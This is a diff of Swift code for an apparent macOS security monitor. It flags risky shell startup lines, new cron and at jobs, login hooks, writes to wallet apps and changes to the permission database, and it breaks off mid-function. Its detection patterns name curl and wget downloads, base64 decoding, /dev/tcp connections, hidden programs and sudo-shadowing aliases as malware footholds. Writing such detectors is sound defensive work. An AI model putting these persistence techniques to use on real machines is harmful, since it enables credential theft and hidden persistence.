@@ -3,78 +3,151 @@
 
 import Foundation
 import Darwin
+import Security
+import SQLite3
 
 // MARK: - Shell startup lines
 
-/// Lines in a shell startup file that do what malware does there: download, decode, drive AppleScript, or start
-/// something hidden or from a shared folder. Comments, aliases and function bodies only run when called, so they don't count.
+/// Lines in a shell startup file that do what malware does there: download, decode, drive AppleScript, open a raw
+/// connection, or run something hidden or from a shared folder. Alias and function bodies only run when called, so they
+/// don't count, unless one stands in for sudo or points at a hidden program; what follows them on the line does.
 /// Keep in step with `Footholds.riskyLines` in the app.
 func riskyLines(_ text: String) -> [(line: String, why: String)] {
     func has(_ s: String, _ pattern: String) -> Bool { s.range(of: pattern, options: .regularExpression) != nil }
+    /// Each command's words, past exec, nohup and the like, without quotes or brackets.
+    func commands(_ s: String) -> [[String]] {
+        s.components(separatedBy: CharacterSet(charactersIn: ";|&")).map { seg in
+            var words = seg.split(separator: " ").map { $0.trimmingCharacters(in: CharacterSet(charactersIn: "\"'(){}")) }
+            while let w = words.first, ["exec", "nohup", "command", "builtin", "nocorrect", "if", "then", "else", "do", "!", "time"].contains(w) || w.isEmpty {
+                words.removeFirst()
+            }
+            return words
+        }
+    }
+    func pathlike(_ w: String) -> Bool { ["/", "~", "$HOME", "${HOME}"].contains(where: w.hasPrefix) }
+    /// A program whose own name is hidden.
+    func hidden(_ w: String) -> Bool {
+        let name = (w as NSString).lastPathComponent
+        return pathlike(w) && name.hasPrefix(".") && name != "." && name != ".."
+    }
+    /// In /tmp or /Users/Shared, or in a hidden folder other than your home's own dot folders such as ~/.local.
+    func tucked(_ w: String) -> Bool {
+        guard pathlike(w) else { return false }
+        if has(w, #"^((/private)?/tmp/|/Users/Shared/)"#) { return true }
+        var folders = w.split(separator: "/").dropLast()
+        if w.hasPrefix("/Users/") { folders = folders.dropFirst(3) } else if !w.hasPrefix("/") { folders = folders.dropFirst(2) }
+        return folders.contains { $0.hasPrefix(".") && $0 != "." && $0 != ".." }
+    }
+    func why(_ line: String) -> String? {
+        let cmd = #"(^|[^\w.$-])"#      // the command itself, bare or with its folder, not the end of a longer name
+        if has(line, cmd + #"(curl|wget|nscurl)\s"#) || line.contains("urlopen(") { return "downloads something" }
+        if has(line, #"base64\s+(-d|-D|--decode)\b|b64decode"#) { return "decodes hidden text" }
+        if has(line, cmd + #"osascript\s"#) { return "runs AppleScript" }
+        if line.contains("/dev/tcp/") || line.contains("/dev/udp/") { return "opens a network connection" }
+        if has(line, #"(^|[\s;])(export\s+)?ZDOTDIR="#) { return "moves where zsh looks for its startup files" }
+        let cmds = commands(line)
+        if cmds.contains(where: { $0.first.map(hidden) == true }) { return "runs a hidden program" }
+        if cmds.contains(where: { ["source", "."].contains($0.first ?? "") && $0.count > 1 && tucked($0[1]) }) { return "runs a file from a hidden or shared folder" }
+        let background = has(line, #"(^|[^&])&\s*\)?\s*(disown\s*)?$|\bnohup\s|\bdisown\b|\bsetsid\s"#)
+        if background && cmds.contains(where: { $0.first.map(tucked) == true }) { return "starts something in the background from a hidden or shared folder" }
+        return nil
+    }
+    /// Braces outside quotes, from `depth`: the depth after the line, and what follows a body that closed on it.
+    func body(_ s: String, _ depth: Int) -> (Int, String) {
+        var d = depth, quote: Character?
+        for i in s.indices {
+            let c = s[i]
+            if let q = quote { if c == q { quote = nil } }
+            else if c == "'" || c == "\"" { quote = c }
+            else if c == "{" { d += 1 }
+            else if c == "}" { d -= 1; if d == 0 { return (0, String(s[s.index(after: i)...])) } }
+        }
+        return (max(0, d), "")
+    }
+    let alias = try! Regex(#"^alias\s+(-\w+\s+)*([\w:.+-]+)=('[^']*'|"[^"]*"|[^\s;&|]*)(.*)$"#)
+    let sudo = "stands in for sudo, which can catch your password"
     var out: [(String, String)] = [], depth = 0
     for raw in text.split(whereSeparator: \.isNewline) {
-        let line = raw.trimmingCharacters(in: .whitespaces)
-        let opens = line.filter { $0 == "{" }.count, closes = line.filter { $0 == "}" }.count
-        let defines = has(line, #"^(function\s+[\w:.-]+|[\w:.-]+\s*\(\s*\))"#)
-        if depth > 0 || defines { depth = max(0, depth + opens - closes); continue }
-        if line.isEmpty || line.hasPrefix("#") || line.hasPrefix("alias ") { continue }
-        let cmd = #"(^|[^\w/.$-])"#
-        var why: String?
-        if has(line, cmd + #"(curl|wget)\s"#) { why = "downloads something" }
-        else if has(line, #"base64\s+(-d|-D|--decode)\b|b64decode"#) { why = "decodes hidden text" }
-        else if has(line, cmd + #"osascript\s"#) { why = "runs AppleScript" }
-        else {
-            // A program run from a hidden path, or anything started in the background from a hidden or shared folder.
-            let background = has(line, #"(^|[^&])&\s*\)?\s*(disown\s*)?$|\bnohup\s|\bdisown\b|\bsetsid\s"#)
-            let hiddenOrShared = has(line, #"/\.[^./\s]|(^|[\s"'(])(/private)?/tmp/|/Users/Shared/"#)
-            let hiddenProgram = line.components(separatedBy: CharacterSet(charactersIn: ";|&")).contains { seg in
-                var words = seg.split(separator: " ").map { $0.trimmingCharacters(in: CharacterSet(charactersIn: "\"'()")) }
-                while let w = words.first, ["exec", "nohup", "command", "("].contains(w) || w.isEmpty { words.removeFirst() }
-                guard let w = words.first, w.hasPrefix("/") || w.hasPrefix("~") || w.hasPrefix("$HOME") || w.hasPrefix("${HOME}") else { return false }
-                let name = (w as NSString).lastPathComponent
-                return name.hasPrefix(".") && name != "." && name != ".."
-            }
-            if hiddenProgram { why = "runs a hidden program" }
-            else if background && hiddenOrShared { why = "starts something in the background from a hidden or shared folder" }
+        let whole = raw.trimmingCharacters(in: .whitespaces)
+        if whole.isEmpty || whole.hasPrefix("#") { continue }
+        var line = whole, found: String?
+        if depth > 0 || has(whole, #"^(function\s+[\w:.-]+|[\w:.-]+\s*\(\s*\))"#) {
+            if depth == 0 && has(whole, #"^(function\s+sudo\b|sudo\s*\(\s*\))"#) { found = sudo }
+            (depth, line) = body(whole, depth)
+        } else if whole.hasPrefix("alias ") {
+            guard let m = whole.wholeMatch(of: alias) else { continue }
+            let program = commands(String(m.output[3].substring ?? "").trimmingCharacters(in: CharacterSet(charactersIn: "'\""))).first?.first ?? ""
+            if m.output[2].substring == "sudo" && !["sudo", "/usr/bin/sudo"].contains(program) { found = sudo }
+            else if hidden(program) || tucked(program) { found = "points a command at a hidden program or a shared folder" }
+            line = String(m.output[4].substring ?? "")
         }
-        if let why { out.append((line, why)) }
+        line = String(line.drop { " \t;&|".contains($0) })
+        if found == nil && !line.isEmpty { found = why(line) }
+        if let found { out.append((whole, found)) }
     }
     return out
 }
 
 // MARK: - Watched places
 
-/// What each change came to: paths written into, and paths removed or moved away.
-func changedPaths(_ event: [String: Any]) -> (into: [String], out: [String])? {
+/// The paths a change writes into. A hard link's source counts: writes through the link name only the link.
+/// Removals don't: taking something away isn't adding to it, and whatever goes in its place is a write.
+func changedPaths(_ event: [String: Any]) -> [String]? {
     func path(_ v: Any?) -> String? { (v as? [String: Any])?["path"] as? String }
     if let c = event["close"] as? [String: Any] {
         guard c["modified"] as? Bool == true, let p = path(c["target"]) else { return nil }
-        return ([p], [])
+        return [p]
     }
     if let r = event["rename"] as? [String: Any] {          // same shapes as the tamper rule reads
         let d = r["destination"] as? [String: Any], new = d?["new_path"] as? [String: Any]
         let into = path(d?["existing_file"]) ?? path(new?["dir"]).map { $0 + "/" + (new?["filename"] as? String ?? "") } ?? firstPath(d)
-        return (into.map { [$0] } ?? [], path(r["source"]).map { [$0] } ?? [])
+        return into.map { [$0] } ?? []
     }
     if let l = (event["link"] ?? event["clone"]) as? [String: Any] {
         let into = path(l["target_dir"]).map { $0 + "/" + (l["target_filename"] as? String ?? l["target_name"] as? String ?? "") }
-        return (into.map { [$0] } ?? [], [])
+        return [into, event["link"] != nil ? path(l["source"]) : nil].compactMap { $0 }
     }
-    if let t = event["truncate"] as? [String: Any], let p = path(t["target"]) { return ([p], []) }
-    if let u = event["unlink"] as? [String: Any], let p = path(u["target"]) { return ([], [p]) }
+    if let t = event["truncate"] as? [String: Any], let p = path(t["target"]) { return [p] }
     return nil
+}
+
+/// A startup file's text: a regular file only, at most 256 KB from each end, bytes that aren't UTF-8 replaced rather than
+/// refused (zsh runs a file with one). Doesn't wait on a pipe. `owner`: only a file that user could read themselves, so a link
+/// to one of root's files reads nothing.
+// ponytail: a line buried more than 256 KB from both ends of a shell file isn't read. Raise `edge` if real ones get that big.
+func readStartupFile(_ path: String, owner: uid_t? = nil) -> String? {
+    let fd = Darwin.open(path, O_RDONLY | O_NONBLOCK | O_CLOEXEC)
+    guard fd >= 0 else { return nil }
+    defer { close(fd) }
+    var st = stat()
+    guard fstat(fd, &st) == 0, st.st_mode & S_IFMT == S_IFREG,
+          owner.map({ st.st_uid == $0 || st.st_mode & S_IROTH != 0 }) ?? true else { return nil }
+    let edge = 256 * 1024, size = Int(st.st_size)
+    func text(at offset: Int, _ count: Int) -> String {
+        var buf = [UInt8](repeating: 0, count: count)
+        let got = pread(fd, &buf, count, off_t(offset))
+        return String(decoding: buf.prefix(max(0, got)), as: UTF8.self)
+    }
+    return size <= 2 * edge ? text(at: 0, size) : text(at: 0, edge) + "\n" + text(at: size - edge, edge)
 }
 
 /// Who wrote last in a startup place, per item, so copying a bundle of a thousand files is one alert, not a thousand.
 var recentChanges: [String: Date] = [:]
 /// What content-checked files held when last seen: risky shell lines, login hooks, cron and at lines.
 var seenLines: [String: Set<String>] = [:]
-/// Wallet apps' signing teams, read when one of their bundles is written and kept a minute.
-var walletTeams: [String: (team: String?, at: Date)] = [:]
+/// Wallet apps' signing teams ("" for none), read at start and every half minute for new ones. Never right after a write:
+/// the writer controls what's on disk then.
+var walletTeams: [String: String] = [:]
+/// When osascript last ran. AppleScript can make Finder and Apple's other apps write anything.
+var lastAppleScript = Date.distantPast
+/// Who signed this helper, and so Deadfall: its own permissions are no news.
+let ownSigner = signer(selfExe)
 
 extension Engine {
-    static let shellFiles = [".zshrc", ".zprofile", ".zshenv", ".bash_profile", ".bashrc", ".profile"]
-    static let systemShellFiles = ["/private/etc/zshrc", "/private/etc/profile"]
+    /// Every startup file zsh and bash read, yours and the system's. Keep in step with `Footholds.shellFiles` in the app.
+    static let shellFiles = [".zshenv", ".zprofile", ".zshrc", ".zlogin", ".zlogout", ".profile", ".bash_profile", ".bash_login", ".bashrc"]
+    static let systemShellFiles = ["zshenv", "zprofile", "zshrc", "zlogin", "zlogout", "zshrc_Apple_Terminal", "profile", "bashrc", "bashrc_Apple_Terminal"]
+        .map { "/private/etc/" + $0 }
     static let hookFiles = ["/private/var/root/Library/Preferences/com.apple.loginwindow.plist", "/Library/Preferences/com.apple.loginwindow.plist"]
     static let cronRoots = ["/private/var/at/tabs/", "/private/var/at/jobs/"]
     static let policyFiles = ["/Library/Managed Preferences/", "/Library/Preferences/com.google.Chrome.plist",
@@ -85,9 +158,12 @@ extension Engine {
                           "Bitcoin-Qt", "Bitcoin Core", "Guarda", "Coinomi", "Coinomi Wallet"]
     /// Apple's programs that write whatever a script tells them to, on top of the ones in `driverTools`.
     static let writerTools: Set<String> = ["rm", "tee", "dd", "install", "sed", "awk", "unzip", "bsdtar", "gzip", "touch", "chmod",
-                                           "plutil", "PlistBuddy", "patch"]
+                                           "plutil", "PlistBuddy", "patch", "authopen"]
+    /// Homebrew's and Nix's programs: signed only for this Mac, and run by you to set things up.
+    static let packageManagers = ["/opt/homebrew/", "/usr/local/Homebrew/", "/usr/local/Cellar/", "/nix/store/"]
 
     var homeDir: String { cfg.home.hasSuffix("/") ? cfg.home : cfg.home + "/" }
+    var shellPaths: [String] { Self.shellFiles.map { homeDir + $0 } + Self.systemShellFiles }
 
     /// Folders where a file starts code, what it is, and when it runs.
     var pluginRoots: [(root: String, what: String, runs: String)] {
@@ -104,18 +180,25 @@ extension Engine {
     }
     var walletBundles: [String] { Self.wallets.flatMap { ["/Applications/\($0).app", homeDir + "Applications/\($0).app"] } }
 
-    /// Byte patterns for the prefilter: every watched place, as a full path, a folder, or a file name a rename names apart.
+    /// Byte patterns for the prefilter. Substrings, so "/Library/QuickLook" covers yours and the system's, "/private/etc" the
+    /// system's shell files and periodic scripts, and "/Applications" every wallet app whatever its case. Quoted file names
+    /// catch a rename, which names the folder and the file apart.
     var watchedNeedles: [String] {
-        let files = Self.shellFiles.map { homeDir + $0 } + Self.systemShellFiles + Self.hookFiles + Self.policyFiles
-        return files + Self.cronRoots + pluginRoots.map(\.root) + walletBundles
-            + ["/Library/Application Support/com.apple.TCC", homeDir + "Library/Application Support/com.apple.TCC"]
-            + (Self.shellFiles + ["com.apple.loginwindow.plist", "com.google.Chrome.plist", "com.microsoft.Edge.plist", "com.brave.Browser.plist"]
-               + Self.wallets.map { $0 + ".app" }).map { "\"\($0)\"" }
+        Self.shellFiles.map { homeDir + $0 } + Self.hookFiles + Self.policyFiles
+            + ["/private/etc", "/private/var/at", "/Library/Security/SecurityAgentPlugins", "/Library/DirectoryServices/PlugIns",
+               "/Library/Spotlight", "/Library/QuickLook", "/Library/Application Support/com.apple.TCC", "/Applications"]
+            + (Self.shellFiles + ["com.apple.loginwindow.plist", "com.google.Chrome.plist", "com.microsoft.Edge.plist", "com.brave.Browser.plist"])
+                .map { "\"\($0)\"" }
     }
 
-    /// Apple's own programs, other than the tools a script drives: Finder, Installer, the App Store, Software Update, Time Machine.
+    /// Apple's own programs from the sealed system: Finder, Installer, the App Store, Software Update, Time Machine. Not the
+    /// tools in /bin and /usr/bin a script drives, and not Apple's apps within ten minutes of osascript, which can drive them.
+    // ponytail: AppleScript sent from inside another program, without osascript, still passes as Finder. And Installer can't
+    // tell a package you opened from one a script installed with a password it phished.
     func expected(_ p: Proc) -> Bool {
-        p.platform && !Self.driverTools.contains(p.name) && !Self.writerTools.contains(p.name)
+        p.platform && ["/System/", "/usr/libexec/", "/Library/Apple/"].contains(where: p.exe.hasPrefix)
+            && !Self.driverTools.contains(p.name) && !Self.writerTools.contains(p.name)
+            && !(p.exe.contains(".app/") && Date().timeIntervalSince(lastAppleScript) < 600)
     }
 
     /// One alert per program and item within ten minutes.
@@ -133,48 +216,62 @@ extension Engine {
             let d = NSDictionary(contentsOfFile: path) as? [String: Any] ?? [:]
             return Set(["LoginHook", "LogoutHook"].compactMap { k in (d[k] as? String).map { "\(k == "LoginHook" ? "login" : "logout") hook: \($0)" } })
         }
-        guard let text = try? String(contentsOfFile: path, encoding: .utf8) else { return [] }
-        return Self.cronRoots.contains(where: path.hasPrefix) ? Self.cronLines(text) : Set(riskyLines(text).map(\.line))
+        guard let text = readStartupFile(path, owner: path.hasPrefix(homeDir) ? cfg.uid : nil) else { return [] }
+        return Self.cronRoots.contains(where: path.hasPrefix) ? Set(Self.cronLines(text)) : Set(riskyLines(text).map(\.line))
     }
 
-    /// The commands in a cron table or an at job. at jobs start with the environment they were scheduled from, which isn't news.
-    static func cronLines(_ text: String) -> Set<String> {
-        Set(text.split(whereSeparator: \.isNewline).map { $0.trimmingCharacters(in: .whitespaces) }.filter {
-            !$0.isEmpty && !$0.hasPrefix("#") && !$0.hasPrefix("umask ") && $0.range(of: #"^\w+=.*; export \w+$"#, options: .regularExpression) == nil
-        })
+    /// The commands in a cron table or an at job, in order. An at job starts with the environment it was scheduled from and
+    /// a cd to its folder, which aren't news, and the environment can hold tokens.
+    static func cronLines(_ text: String) -> [String] {
+        text.split(whereSeparator: \.isNewline).map { $0.trimmingCharacters(in: .whitespaces) }.filter {
+            !$0.isEmpty && !$0.hasPrefix("#") && !$0.hasPrefix("umask ")
+                && $0.range(of: #"^(\w+=.*; export \w+|cd .+ \|\| \{|echo 'Execution directory inaccessible' >&2|exit 1|\})$"#, options: .regularExpression) == nil
+        }
     }
 
-    /// Reads what content-checked files hold at start, so only what's added later raises an alert.
+    /// Reads what content-checked files hold at start, so only what's added later raises an alert, and pins wallet apps' teams.
     func rememberFootholds() {
         let fm = FileManager.default
-        let cron = Self.cronRoots.flatMap { r in ((try? fm.contentsOfDirectory(atPath: r)) ?? []).map { r + $0 } }
-        for f in Self.shellFiles.map({ homeDir + $0 }) + Self.systemShellFiles + Self.hookFiles + cron { seenLines[f] = snapshot(f) }
+        let cron = Self.cronRoots.flatMap { r in ((try? fm.contentsOfDirectory(atPath: r)) ?? []).filter { !$0.hasPrefix(".") }.map { r + $0 } }
+        for f in shellPaths + Self.hookFiles + cron { seenLines[f] = snapshot(f) }
+        pinWallets()
+    }
+
+    /// Every half minute, from the event loop. Re-reading the shell files catches what events miss: one swapped for a link, or
+    /// written through a link or a hard link, which events name by the other path. Nobody to name, so the alert says "Something".
+    func recheck(now: Date) -> [Verdict] {
+        pinWallets()
+        return shellPaths.compactMap { startupChange(Proc(pid: 0, exe: ""), $0, now: now) }
+    }
+
+    func pinWallets() {
+        for b in walletBundles where walletTeams[b] == nil && FileManager.default.fileExists(atPath: b) { walletTeams[b] = Self.team(of: b) }
+    }
+
+    static func team(of bundle: String) -> String {
+        let s = signer(bundle) ?? ""
+        return ["apple", "adhoc", "self-signed"].contains(s) ? "" : s
     }
 
     /// A change in a startup place, a wallet app or macOS's permission database. nil: nothing watched, or expected.
     func onChange(_ event: [String: Any], _ p: Proc, now: Date) -> Verdict? {
-        guard let (into, out) = changedPaths(event) else { return nil }
-        for path in into + out {
-            if let bundle = walletBundles.first(where: { path == $0 || path.hasPrefix($0 + "/") }) {
-                if expected(p) || p.exe.hasPrefix(bundle + "/") || recentChanges["\(p.pid)|\(bundle)"].map({ now.timeIntervalSince($0) < 600 }) == true { return nil }
-                return walletWrite(p, path, bundle: bundle, team: walletTeam(bundle, now), now: now)
+        guard let paths = changedPaths(event) else { return nil }
+        for path in paths {
+            let lower = path.lowercased()           // the disk ignores case: exodus.app is Exodus.app
+            if let bundle = walletBundles.first(where: { lower == $0.lowercased() || lower.hasPrefix($0.lowercased() + "/") }) {
+                if expected(p) || p.exe.lowercased().hasPrefix(bundle.lowercased() + "/")
+                    || recentChanges["\(p.pid)|\(bundle)"].map({ now.timeIntervalSince($0) < 600 }) == true { return nil }
+                let team = walletTeams[bundle] ?? Self.team(of: bundle)
+                return walletWrite(p, path, bundle: bundle, team: team.isEmpty ? nil : team, now: now)
             }
         }
-        for path in into { if let v = startupChange(p, path, now: now) { return v } }
+        for path in paths { if let v = startupChange(p, path, now: now) { return v } }
         return nil
-    }
-
-    func walletTeam(_ bundle: String, _ now: Date) -> String? {
-        if let c = walletTeams[bundle], now.timeIntervalSince(c.at) < 60 { return c.team }
-        let s = signer(bundle)
-        let team = ["apple", "adhoc", "self-signed"].contains(s) ? nil : s
-        walletTeams[bundle] = (team, now)
-        return team
     }
 
     /// Anything writing inside a wallet app but Apple's installers, you in Finder, the app itself or its own developer's updater.
     func walletWrite(_ p: Proc, _ path: String, bundle: String, team: String?, now: Date) -> Verdict? {
-        guard !expected(p), !p.exe.hasPrefix(bundle + "/"), team == nil || p.teamID != team, once(p, bundle, now) else { return nil }
+        guard !expected(p), !p.exe.lowercased().hasPrefix(bundle.lowercased() + "/"), team == nil || p.teamID != team, once(p, bundle, now) else { return nil }
         let name = ((bundle as NSString).lastPathComponent as NSString).deletingPathExtension
         // ponytail: a Homebrew cask upgrading a wallet moves it with mv and rm, so it alerts too. The app's wallet check says whether it's still genuine.
         return Verdict(rule: "wallet-changed", severity: .critical, title: "\(p.name) changed your \(name) app",
@@ -188,32 +285,22 @@ extension Engine {
             Verdict(rule: "startup-changed", severity: sev, title: title, detail: detail, freeze: false, target: path)
         }
         // Content-checked: only what's new counts, so editing your own ~/.zshrc is quiet and a curl line slipped in isn't.
-        let content = Self.shellFiles.map({ homeDir + $0 }) + Self.systemShellFiles + Self.hookFiles
-        if content.contains(path) || Self.cronRoots.contains(where: path.hasPrefix) {
+        if shellPaths.contains(path) || Self.hookFiles.contains(path) || Self.cronRoots.contains(where: path.hasPrefix) {
             let lines = snapshot(path), new = lines.subtracting(seenLines[path] ?? [])
             seenLines[path] = lines
-            guard let first = new.sorted().first else { return nil }
-            if Self.hookFiles.contains(path) {
-                return alert(.high, "A login hook was set", "\(p.exe) set a \(first). It runs as root every time someone logs in." + (p.name == "cfprefsd" ? " It went through macOS's settings store, so Deadfall can't tell which program asked." : "") + " Nothing on a current Mac needs one. If you didn't set it, ask for help removing it.")
-            }
-            if Self.cronRoots.contains(where: path.hasPrefix) {
-                let risky = riskyLines(new.joined(separator: "\n")).first
-                return alert(risky == nil ? .medium : .high, path.hasPrefix("/private/var/at/jobs/") ? "A one-time task was scheduled" : "A scheduled task was added",
-                             "\(p.name) added “\(risky?.line ?? first)”. It runs on its own, even when you're not using the Mac." + (risky.map { " This line \($0.why)." } ?? "") + " See it on Deadfall's Startup items page.")
-            }
-            let why = riskyLines(first).first?.why ?? "runs something"
-            return alert(.high, "\(p.name) added a risky line to \(shown)",
-                         "\(p.exe) changed \(shown), which runs every time a terminal opens. The new line \(why): “\(first)”. If you didn't add it, delete that line.")
+            return contentChange(p, path, new: new, now: now)
         }
         if let w = pluginRoots.first(where: { path.hasPrefix($0.root) }) {
             let item = w.root.hasSuffix("/") ? w.root + (path.dropFirst(w.root.count).split(separator: "/").first.map(String.init) ?? "") : w.root
             guard !expected(p), once(p, item, now) else { return nil }
-            return alert(p.teamID.isEmpty ? .high : .medium, "\(p.name) added \(w.what)",
+            // Homebrew installing a Quick Look cask is you; it's kept in the log without a notification.
+            let sev: Severity = Self.packageManagers.contains(where: p.exe.hasPrefix) ? .low : p.teamID.isEmpty ? .high : .medium
+            return alert(sev, "\(p.name) added \(w.what)",
                          "\(p.exe) wrote \(shown). \(w.runs) If you didn't just install something that needs it, check it on Deadfall's Startup items page.")
         }
         if Self.policyFiles.contains(where: { path == $0 || (path.hasPrefix($0) && $0.hasSuffix("/")) }) {
             guard !(p.platform && (["mdmclient", "ManagedClient"].contains(p.name) || p.exe.hasPrefix(Self.installer))), once(p, path, now) else { return nil }
-            return alert(expected(p) || !p.teamID.isEmpty ? .medium : .high, "Browser or managed settings changed",
+            return alert(expected(p) || p.exe == "/usr/sbin/cfprefsd" || !p.teamID.isEmpty ? .medium : .high, "Browser or managed settings changed",
                          "\(p.exe) changed \(shown). Settings like these can force browser extensions, a home page or a proxy on you."
                          + (p.name == "cfprefsd" ? " It went through macOS's settings store, so Deadfall can't tell which program asked." : "")
                          + " If your Mac isn't managed by work or school, check them on Deadfall's Startup items page.")
@@ -224,6 +311,36 @@ extension Engine {
                          "\(p.exe) wrote \(shown), where macOS records which apps may use the camera, the microphone, your files and more. Only macOS itself should change it. Check the Permissions list on Deadfall's Mic, camera & keys page.")
         }
         return nil
+    }
+
+    /// What a content-checked file's new lines come to: a login hook, a cron or at job, or a risky shell line. A shell file
+    /// changed by a program nobody verifiable signed is worth knowing about even when nothing new looks risky; Homebrew's and
+    /// Nix's programs, which set up shells, stay quiet.
+    func contentChange(_ p: Proc, _ path: String, new: Set<String>, now: Date) -> Verdict? {
+        let shown = path.hasPrefix(homeDir) ? "~/" + path.dropFirst(homeDir.count) : path
+        let who = p.exe.isEmpty ? "Something" : p.name, exe = p.exe.isEmpty ? "A program" : p.exe
+        func alert(_ sev: Severity, _ title: String, _ detail: String) -> Verdict {
+            Verdict(rule: "startup-changed", severity: sev, title: title, detail: detail, freeze: false, target: path)
+        }
+        let cron = Self.cronRoots.contains(where: path.hasPrefix)
+        if cron && (path as NSString).lastPathComponent.hasPrefix(".") { return nil }        // at's job counter, .SEQ
+        guard let first = new.sorted().first else {
+            guard shellPaths.contains(path), !p.exe.isEmpty, !p.platform, p.teamID.isEmpty,
+                  !Self.packageManagers.contains(where: p.exe.hasPrefix), once(p, path, now) else { return nil }
+            return alert(.medium, "\(p.name) changed \(shown)",
+                         "\(p.exe) changed \(shown), which runs every time a terminal opens, and nobody verifiable signed \(p.name). Nothing new in it looks risky. If you didn't just install something that sets up your terminal, open \(shown) and check what changed.")
+        }
+        if Self.hookFiles.contains(path) {
+            return alert(.high, "A login hook was set", "\(exe) set a \(first). It runs as root every time someone logs in." + (p.name == "cfprefsd" ? " It went through macOS's settings store, so Deadfall can't tell which program asked." : "") + " Nothing on a current Mac needs one. If you didn't set it, ask for help removing it.")
+        }
+        if cron {
+            let risky = riskyLines(new.sorted().joined(separator: "\n")).first
+            return alert(risky == nil ? .medium : .high, path.hasPrefix("/private/var/at/jobs/") ? "A one-time task was scheduled" : "A scheduled task was added",
+                         "\(who) added “\(risky?.line ?? first)”. It runs on its own, even when you're not using the Mac." + (risky.map { " This line \($0.why)." } ?? "") + " See it on Deadfall's Startup items page.")
+        }
+        let why = riskyLines(first).first?.why ?? "runs something"
+        return alert(.high, "\(who) added a risky line to \(shown)",
+                     "\(exe) changed \(shown), which runs every time a terminal opens. The new line \(why): “\(first)”. If you didn't add it, delete that line.")
     }
 }
 
@@ -246,23 +363,29 @@ extension Engine {
     /// nil: another permission, taking one away, Deadfall itself, or Apple's own code given one the normal way.
     static func permission(_ t: [String: Any], by: Proc, app: String?, signer: String?) -> Verdict? {
         let identity = t["identity"] as? String ?? ""
+        // Deadfall: its helper's path, which only root can write to, or its exact ID signed like this helper. A name that only
+        // contains Deadfall's is anybody's.
+        let ours = identity == helperPath || (identity == "local.deadfall.app" && signer != nil && signer == ownSigner)
         guard let perm = powerful[t["service"] as? String ?? ""], [1, 2].contains(t["update_type"] as? Int ?? 0),   // created or changed,
-              [2, 3].contains(t["right"] as? Int ?? 0), !identity.contains("local.deadfall") else { return nil }      // to allowed or limited
+              [2, 3].contains(t["right"] as? Int ?? 0), !ours else { return nil }                                   // to allowed or limited
         // A prompt you answered (2) or a switch in System Settings (3), or Apple's own services. tccutil can only take permissions
         // away, and a direct write to the database never reaches tccd; the permission records rule catches that.
         let normal = [2, 3].contains(t["reason"] as? Int ?? 0) || by.exe.isEmpty
             || (by.platform && !driverTools.contains(by.name) && !writerTools.contains(by.name))
         if signer == "apple" && normal { return nil }
         let unsigned = app != nil && [nil, "adhoc", "self-signed"].contains(signer)
+        // An app you build in Xcode is signed for this Mac only, and asks again after every build.
+        let built = normal && unsigned && app?.contains("/Library/Developer/Xcode/DerivedData/") == true
         let name = app.map(bundleName) ?? identity
         let who = by.exe.isEmpty ? "macOS" : "\(by.name), " + (by.platform ? "part of macOS" : by.teamID.isEmpty ? "not signed by a known developer" : "signed by team \(by.teamID)")
         var detail = "Given by \(who)."
-        if app == nil { detail += " Deadfall couldn't find \(identity) on this Mac to check who signed it." }
+        if app == nil { detail += " Deadfall couldn't find \(identity) on this Mac to check who signed it. Malware hides where Deadfall doesn't look." }
+        else if built { detail += " \(name) was built in Xcode on this Mac." }
         else if unsigned { detail += " \(name) isn't signed by a known developer, so there's no telling who made it." }
         if !normal { detail += " It didn't come from System Settings or a prompt you answered." }
         if t["reason"] as? Int == 6 { detail += " A management profile set it." }
         detail += " If you didn't allow this, turn it off in System Settings, Privacy & Security, \(perm.section)."
-        return Verdict(rule: "permission", severity: unsigned || !normal ? .high : .medium, title: "\(name) now has \(perm.has)",
+        return Verdict(rule: "permission", severity: app == nil || (unsigned && !built) || !normal ? .high : .medium, title: "\(name) now has \(perm.has)",
                        detail: detail, freeze: false, target: app ?? identity)
     }
 
@@ -272,31 +395,57 @@ extension Engine {
               [2, 3].contains(t["right"] as? Int ?? 0) else { return nil }
         let by = (t["instigator"] as? [String: Any]).map { Proc($0) } ?? actor
         let identity = t["identity"] as? String ?? ""
-        let app = appPath(identity, byPath: t["identity_type"] as? Int == 1, hints: [Proc(t["responsible"] as? [String: Any]), by, actor])
+        let app = appPath(identity, byPath: t["identity_type"] as? Int == 1, hints: [Proc(t["responsible"] as? [String: Any]), by, actor],
+                      service: t["service"] as? String ?? "")
         let sig = app.flatMap(signer)
         guard let v = Self.permission(t, by: by, app: app, signer: sig) else { return nil }
         let who = Proc(pid: 0, exe: app ?? "", teamID: sig.map { ["apple", "adhoc", "self-signed"].contains($0) ? "" : $0 } ?? "", platform: sig == "apple")
         return (who, v)
     }
 
-    /// Where an app named by a permission lives: its path, a process that is it, or an app with that bundle ID in Applications.
+    /// Where an app named by a permission lives: its path, a process that is it, or an app with that bundle ID in Applications
+    /// that is the code macOS recorded with the grant. Another app can claim the same ID.
     // ponytail: looks in the Applications folders and one level of subfolders; an app run from elsewhere shows as not found.
-    func appPath(_ identity: String, byPath: Bool, hints: [Proc]) -> String? {
+    func appPath(_ identity: String, byPath: Bool, hints: [Proc], service: String = "") -> String? {
         let fm = FileManager.default
         if byPath { return fm.fileExists(atPath: identity) ? identity : nil }
         if let p = hints.first(where: { $0.signingID == identity && !$0.exe.isEmpty }) {
             return p.exe.range(of: ".app/").map { String(p.exe[..<$0.lowerBound]) + ".app" } ?? p.exe
         }
+        lazy var wanted = service.isEmpty ? nil : grantRequirement(service, identity)
         for dir in ["/Applications", "/Applications/Utilities", homeDir + "Applications", "/System/Applications", "/System/Applications/Utilities"] {
             let items = ((try? fm.contentsOfDirectory(atPath: dir)) ?? []).map { dir + "/" + $0 }
             let nested = items.filter { !$0.hasSuffix(".app") }.flatMap { d in ((try? fm.contentsOfDirectory(atPath: d)) ?? []).map { d + "/" + $0 } }
             for app in items + nested where app.hasSuffix(".app")
-                && (NSDictionary(contentsOfFile: app + "/Contents/Info.plist")?["CFBundleIdentifier"] as? String) == identity {
+                && (NSDictionary(contentsOfFile: app + "/Contents/Info.plist")?["CFBundleIdentifier"] as? String) == identity
+                && wanted.map({ satisfies(app, $0) }) != false {
                 return app
             }
         }
         return nil
     }
+
+    /// The code requirement macOS recorded with a grant, from whichever permission database has it. nil: none, or unreadable.
+    func grantRequirement(_ service: String, _ client: String) -> Data? {
+        for db in ["/" + Self.tccDB, homeDir + Self.tccDB] {
+            var h: OpaquePointer?, st: OpaquePointer?
+            defer { sqlite3_finalize(st); sqlite3_close(h) }
